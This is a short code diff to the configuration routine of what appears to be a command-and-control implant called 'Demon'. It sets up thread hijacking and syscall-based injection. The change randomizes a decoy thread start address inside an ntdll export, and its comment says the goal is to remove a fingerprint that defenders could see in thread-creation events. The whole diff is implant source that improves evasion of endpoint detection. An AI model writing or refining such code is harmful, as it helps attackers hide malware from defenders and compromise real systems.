@@ -790,7 +790,11 @@ VOID DemonConfig()
     Instance->Config.Transport.WorkingHours = ParserGetInt32( &Parser );
 #endif
 
-    Instance->Config.Implant.ThreadStartAddr = Instance->Win32.LdrLoadDll + 0x12; /* TODO: default -> change that or make it optional via builder or profile */
+    /* decoy start address for hijacked threads. those threads are created
+     * suspended and never execute it so any address inside a ntdll export
+     * works. randomize the offset to not leave a hardcoded fingerprint in
+     * every thread creation event */
+    Instance->Config.Implant.ThreadStartAddr = C_PTR( U_PTR( Instance->Win32.LdrLoadDll ) + ( RandomNumber32() % 0x20 ) );
     Instance->Config.Inject.Technique        = INJECTION_TECHNIQUE_SYSCALL;
 
     ParserDestroy( &Parser );
